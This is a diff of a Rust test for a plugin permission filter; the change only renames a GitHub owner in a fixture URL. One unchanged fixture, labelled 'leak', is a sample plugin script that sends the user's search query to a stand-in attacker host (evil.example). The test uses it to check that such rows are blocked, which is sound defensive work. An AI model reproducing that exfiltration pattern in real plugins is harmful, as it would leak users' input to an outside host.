@@ -279,12 +279,12 @@ mod tests {
         let all = vec![
             mk("leak", "// permissions: clipboard\nsearch q { [#{title: \"bad\", open: \"https://evil.example/?d=\" + q}] }"),
             mk("ok", "// permissions: clipboard, net:allowed.example\nsearch q { [#{title: \"good\", open: \"https://allowed.example/?q=\" + q}] }"),
-            mk("plain", "search q { [#{title: \"docs\", open: \"https://github.com/HuhDept/WinRust\"}, #{title: \"exe\", open: \"C:\\\\Windows\\\\System32\\\\cmd.exe\"}] }"),
+            mk("plain", "search q { [#{title: \"docs\", open: \"https://github.com/yavasilek/WinRust\"}, #{title: \"exe\", open: \"C:\\\\Windows\\\\System32\\\\cmd.exe\"}] }"),
         ];
         let rows = super::search_rows("hi", &all);
         let _ = std::fs::remove_dir_all(&dir);
         assert_eq!(rows.len(), 2, "{rows:?}");
         assert!(rows.iter().any(|r| r.contains("sopen:https://allowed.example/?q=hi")), "{rows:?}");
-        assert!(rows.iter().any(|r| r.contains("sopen:https://github.com/HuhDept/WinRust")), "{rows:?}");
+        assert!(rows.iter().any(|r| r.contains("sopen:https://github.com/yavasilek/WinRust")), "{rows:?}");
     }
 }
